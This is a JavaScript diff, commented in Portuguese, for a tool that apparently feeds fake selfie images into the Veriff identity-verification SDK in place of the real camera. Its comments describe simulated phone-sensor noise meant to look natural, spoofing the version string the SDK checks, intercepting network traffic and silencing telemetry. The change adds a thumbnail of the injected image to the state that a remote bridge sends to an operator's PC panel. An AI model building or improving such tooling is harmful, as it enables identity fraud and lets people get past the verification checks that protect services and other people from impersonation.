@@ -63,8 +63,8 @@
        a foto é enviada direto ao fluxo do SDK. */
     qualidadeAutomatica: true,       // ajusta a saída p/ proporção de celular ao injetar imagem
     perfilAutomatico: '1080x1920',   // perfil aplicado automaticamente (iPhone XS selfie)
-    envioAutomatico: true,           // envia a foto ao fluxo do SDK assim que é selecionada
-    envioAtrasoMs: 700,              // espera o quadro/reconexão estabilizar antes do auto-envio
+    envioAutomatico: false,          // NÃO envia sozinho: fica em prévia/ajuste até clicar em Enviar
+    envioAtrasoMs: 700,              // mantido p/ compatibilidade (só usado se envioAutomatico=true)
 
     /* sensor CMOS simulado */
     grain: 25,               // intensidade do ruído digital (±25 níveis)
@@ -104,7 +104,7 @@
      pública (FluxoDigital.version) leem todos daqui. Antes eram três strings
      soltas ('3.0.0', '3.14.2', '2.0.0') e o SDK do Veriff compara exatamente
      essa string para decidir se a sessão avança. */
-  const FD_VERSION = '3.9.0';
+  const FD_VERSION = '3.9.1';
 
   /* Filtro sutil de "câmera de celular" — aparência natural no quadro enviado. */
   const FILTRO_NATURAL = 'contrast(1.03) saturate(1.04)';
@@ -2871,6 +2871,20 @@
     /* ── ponte remota: envia estado e aplica comandos do painel do PC ── */
     if (modoRemoto) {
       let ultimoComandoId = 0;
+      const thumbnailRemoto = () => {
+        try {
+          const s = motor.saida;
+          if (!s || !s.width) return null;
+          const maxDim = 200;
+          const k = Math.min(1, maxDim / Math.max(s.width, s.height));
+          const tw = Math.max(2, Math.round(s.width * k));
+          const th = Math.max(2, Math.round(s.height * k));
+          const c = doc.createElement('canvas');
+          c.width = tw; c.height = th;
+          c.getContext('2d').drawImage(s, 0, 0, tw, th);
+          return c.toDataURL('image/jpeg', 0.55);
+        } catch (e) { return null; }
+      };
       const snapshotRemoto = () => ({
         versao: FD_VERSION, ts: Date.now(),
         etapa: FluxoEstado.etapa, detalhe: FluxoEstado.detalhe,
@@ -2886,6 +2900,7 @@
         alvoSDK: Injetor.ultimoAlvo ? (Injetor.ultimoAlvo.id || Injetor.ultimoAlvo.getAttribute('data-testid') || 'video') : null,
         redeResumo: { interceptados: Rede.interceptados, passagens: Rede.passagens, telemetrias: Rede.silenciosos },
         rede: Rede.registros.slice(-120),
+        thumbnail: thumbnailRemoto(),
         logs: historicoLog.slice(-400)
       });
       const postarEstado = () => {
